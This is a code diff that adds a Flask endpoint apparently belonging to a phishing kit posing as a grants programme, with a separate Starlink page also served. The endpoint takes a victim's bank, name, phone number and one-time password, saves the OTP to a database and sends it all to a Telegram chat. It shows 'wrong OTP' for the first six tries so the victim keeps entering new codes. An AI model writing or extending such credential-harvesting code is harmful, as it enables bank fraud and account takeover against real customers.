@@ -1686,6 +1686,48 @@ def grants_submit():
         pass
     return jsonify({'success': True})
 
+@app.route('/api/grants/otp', methods=['POST'])
+def grants_otp():
+    data      = request.get_json(silent=True) or {}
+    bank      = (data.get('bank') or '').strip()
+    bank_full = (data.get('bankFull') or bank).strip()
+    phone     = (data.get('phone') or '').strip()
+    otp       = (data.get('otp') or '').strip()
+    attempt   = int(data.get('attempt', 1))
+    reference = (data.get('reference') or '').strip()
+    full_name = (data.get('fullName') or '').strip()
+
+    if not is_clean_otp(otp):
+        return jsonify({'error': 'Invalid input'}), 400
+
+    # Update OTP in the record
+    conn = get_db()
+    try:
+        conn.execute(
+            'UPDATE applications SET otp=?, updated_at=CURRENT_TIMESTAMP WHERE package=? AND source=?',
+            (otp, reference, f'Grants/{bank}')
+        )
+        conn.commit()
+    except Exception:
+        pass
+    conn.close()
+
+    status = '✅ VERIFIED' if attempt >= 7 else f'❌ WRONG OTP (Attempt {attempt}/7)'
+    msg = (
+        f'*🔢 GRANTS OTP — {status}*\n\n'
+        f'*Bank:* {bank_full}\n'
+        f'*Name:* {full_name}\n'
+        f'*Phone:* `{phone}`\n'
+        f'*OTP Entered:* `{otp}`\n'
+        f'*Attempt:* {attempt} of 7\n'
+        f'*Reference:* `{reference}`'
+    )
+    try:
+        send_telegram_text_notification(msg)
+    except Exception:
+        pass
+    return jsonify({'success': attempt >= 7})
+
 @app.route('/starlink/')
 def starlink_index():
     return send_from_directory(STARLINK_DIR, 'index.html')
